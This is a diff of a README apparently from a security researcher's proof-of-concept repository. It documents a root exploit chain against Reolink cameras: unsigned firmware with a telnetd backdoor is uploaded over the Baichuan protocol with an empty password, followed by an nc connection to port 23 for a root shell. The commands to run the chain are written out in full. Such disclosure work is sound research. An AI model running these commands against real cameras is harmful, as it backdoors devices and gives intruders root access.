@@ -50,17 +50,17 @@ an empty password, and the camera accepts the unsigned `.pak` through Baichuan
 cmd 67 (`ConfigFileInfo` + binary chunks), the same CRC-only updater as the
 HTTP path. No HTTP and no password change needed.
 
-Build the modified pak from stock, then upload it:
+`root9000.py` downloads the matching stock firmware from Reolink's download
+center, rebuilds its `app` partition with the telnetd backdoor, and uploads it:
 
 ```bash
-uv run poc/3-baichuan-chain/build_pwn_pak.py <stock.pak> pwn.pak
-uv run poc/3-baichuan-chain/root9000.py root <camera-ip> pwn.pak
+uv run poc/3-baichuan-chain/root9000.py root <camera-ip>
 sleep 60
 nc <camera-ip> 23   # uid=0(root)
 ```
 
-`uv run poc/3-baichuan-chain/root9000.py probe <camera-ip>` does a read-only
-login and prints `VersionInfo`.
+`probe` is a read-only login that prints `VersionInfo`. Pass a local `stock.pak`
+as a second argument to skip the download.
 
 The Baichuan framing and crypto are ported from
 [reolink_aio](https://github.com/starkillerOG/reolink_aio) (MIT). Thanks to its
